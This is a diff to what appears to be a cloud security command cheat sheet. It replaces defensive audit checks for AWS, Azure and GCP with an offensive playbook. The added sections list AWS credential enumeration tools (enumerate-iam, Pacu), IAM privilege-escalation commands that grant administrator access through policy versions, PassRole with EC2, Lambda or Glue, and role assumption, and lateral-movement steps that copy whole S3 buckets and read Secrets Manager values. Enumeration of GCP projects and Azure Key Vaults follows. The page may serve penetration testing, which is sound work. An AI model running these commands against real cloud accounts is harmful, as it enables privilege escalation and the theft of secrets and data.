@@ -39,59 +39,35 @@ Commands assume configured CLI identities. AWS examples without an explicit prof
 
 <details open>
 
-<summary>Identity & Scope</summary>
+<summary>AWS Credential Enumeration</summary>
 
-{% code title="Resolve AWS principal using a named CLI profile" overflow="wrap" %}
-```bash
-aws sts get-caller-identity --profile audit --output json
+{% code title="Who am I? — shows account ID, user/role ARN" overflow="wrap" %}
+```text
+aws sts get-caller-identity
 ```
 {% endcode %}
 
-{% code title="Inspect selected Azure account and tenant" overflow="wrap" %}
-```bash
-az account show --query '{subscription:id,tenant:tenantId,user:user.name}' -o json
+{% code title="List policies attached to a user" overflow="wrap" %}
+```text
+aws iam list-attached-user-policies --user-name <user>
 ```
 {% endcode %}
 
-{% code title="Show active Google Cloud identities" overflow="wrap" %}
-```bash
-gcloud auth list --filter=status:ACTIVE
+{% code title="List groups the user belongs to" overflow="wrap" %}
+```text
+aws iam list-groups-for-user --user-name <user>
 ```
 {% endcode %}
 
-{% code title="Read the current Google Cloud project setting" overflow="wrap" %}
-```bash
-gcloud config get-value project
+{% code title="Enumerate all IAM permissions by brute-forcing API calls" overflow="wrap" %}
+```text
+python3 enumerate-iam.py --access-key AKIA... --secret-key ...
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>Permissions & Trust</summary>
-
-{% code title="Inspect a specific AWS role trust document" overflow="wrap" %}
-```bash
-aws iam get-role --role-name AuditRole --query 'Role.AssumeRolePolicyDocument'
-```
-{% endcode %}
-
-{% code title="Enumerate role grants for a specific Azure principal" overflow="wrap" %}
-```bash
-az role assignment list --assignee PRINCIPAL_ID --all -o table
-```
-{% endcode %}
-
-{% code title="Retrieve project-level Google Cloud IAM bindings" overflow="wrap" %}
-```bash
-gcloud projects get-iam-policy PROJECT_ID --format=json
-```
-{% endcode %}
-
-{% code title="Read AWS account password policy" overflow="wrap" %}
-```bash
-aws iam get-account-password-policy --profile audit
+{% code title="AWS exploitation framework — automated privilege escalation and enumeration" overflow="wrap" %}
+```text
+pacu
 ```
 {% endcode %}
 
@@ -99,29 +75,35 @@ aws iam get-account-password-policy --profile audit
 
 <details open>
 
-<summary>Storage & Network Exposure</summary>
+<summary>AWS Privilege Escalation</summary>
 
-{% code title="Check AWS account-level S3 public access blocks" overflow="wrap" %}
-```bash
-aws s3control get-public-access-block --account-id ACCOUNT_ID
+{% code title="iam:CreatePolicyVersion — create new policy version with AdministratorAccess" overflow="wrap" %}
+```text
+aws iam create-policy-version --policy-arn <arn> --policy-document file://admin.json --set-as-default
 ```
 {% endcode %}
 
-{% code title="Inspect ingress rules on an EC2 security group" overflow="wrap" %}
-```bash
-aws ec2 describe-security-groups --group-ids sg-0123456789abcdef0
+{% code title="iam:PassRole + ec2:RunInstances — create EC2 with admin role attached" overflow="wrap" %}
+```text
+aws ec2 run-instances --iam-instance-profile Name=AdminRole --image-id ami-xxx --instance-type t2.micro
 ```
 {% endcode %}
 
-{% code title="Review an Azure network security group" overflow="wrap" %}
-```bash
-az network nsg show -g RESOURCE_GROUP -n NSG_NAME -o json
+{% code title="iam:PassRole + lambda:CreateFunction + lambda:InvokeFunction — Lambda privesc" overflow="wrap" %}
+```text
+aws lambda create-function --function-name privesc --role arn:aws:iam::ACCT:role/AdminRole ...
 ```
 {% endcode %}
 
-{% code title="Inspect a Google Cloud bucket IAM policy" overflow="wrap" %}
-```bash
-gcloud storage buckets get-iam-policy gs://BUCKET_NAME
+{% code title="sts:AssumeRole — assume higher-privileged role" overflow="wrap" %}
+```text
+aws sts assume-role --role-arn arn:aws:iam::ACCT:role/HighPrivRole --role-session-name pwn
+```
+{% endcode %}
+
+{% code title="glue:CreateDevEndpoint — endpoint receives credentials of passed role" overflow="wrap" %}
+```text
+aws glue create-dev-endpoint --endpoint-name pwn --role-arn arn:aws:iam::ACCT:role/AdminRole
 ```
 {% endcode %}
 
@@ -129,23 +111,107 @@ gcloud storage buckets get-iam-policy gs://BUCKET_NAME
 
 <details open>
 
-<summary>Audit Visibility</summary>
+<summary>AWS Lateral Movement</summary>
 
-{% code title="List AWS trail configurations including shadow trails" overflow="wrap" %}
-```bash
-aws cloudtrail describe-trails --include-shadow-trails
+{% code title="List all accessible S3 buckets" overflow="wrap" %}
+```text
+aws s3 ls
 ```
 {% endcode %}
 
-{% code title="Inspect Azure diagnostic settings on a resource" overflow="wrap" %}
-```bash
-az monitor diagnostic-settings list --resource RESOURCE_ID
+{% code title="Download entire bucket contents" overflow="wrap" %}
+```text
+aws s3 cp s3://bucket/ . --recursive
 ```
 {% endcode %}
 
-{% code title="Query recent Google Cloud admin activity" overflow="wrap" %}
-```bash
-gcloud logging read 'logName:"cloudaudit.googleapis.com%2Factivity"' --project=PROJECT_ID --limit=20 --format=json
+{% code title="List all EC2 instances with IPs and tags" overflow="wrap" %}
+```text
+aws ec2 describe-instances --query 'Reservations[].Instances[].[InstanceId,PublicIpAddress,Tags]'
+```
+{% endcode %}
+
+{% code title="List all secrets in Secrets Manager" overflow="wrap" %}
+```text
+aws secretsmanager list-secrets
+```
+{% endcode %}
+
+{% code title="Retrieve secret value — credentials, API keys, DB passwords" overflow="wrap" %}
+```text
+aws secretsmanager get-secret-value --secret-id <name>
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>GCP Enumeration</summary>
+
+{% code title="List current authenticated identities" overflow="wrap" %}
+```text
+gcloud auth list
+```
+{% endcode %}
+
+{% code title="List all accessible GCP projects" overflow="wrap" %}
+```text
+gcloud projects list
+```
+{% endcode %}
+
+{% code title="List service accounts in current project" overflow="wrap" %}
+```text
+gcloud iam service-accounts list
+```
+{% endcode %}
+
+{% code title="List all VM instances across zones" overflow="wrap" %}
+```text
+gcloud compute instances list
+```
+{% endcode %}
+
+{% code title="List all accessible GCS buckets" overflow="wrap" %}
+```text
+gcloud storage ls
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Azure Enumeration</summary>
+
+{% code title="List accessible Azure subscriptions" overflow="wrap" %}
+```text
+az account list
+```
+{% endcode %}
+
+{% code title="List all virtual machines" overflow="wrap" %}
+```text
+az vm list -o table
+```
+{% endcode %}
+
+{% code title="List Key Vaults — may contain secrets, certificates, keys" overflow="wrap" %}
+```text
+az keyvault list
+```
+{% endcode %}
+
+{% code title="List all storage accounts" overflow="wrap" %}
+```text
+az storage account list
+```
+{% endcode %}
+
+{% code title="List all RBAC role assignments across subscription" overflow="wrap" %}
+```text
+az role assignment list --all
 ```
 {% endcode %}
 
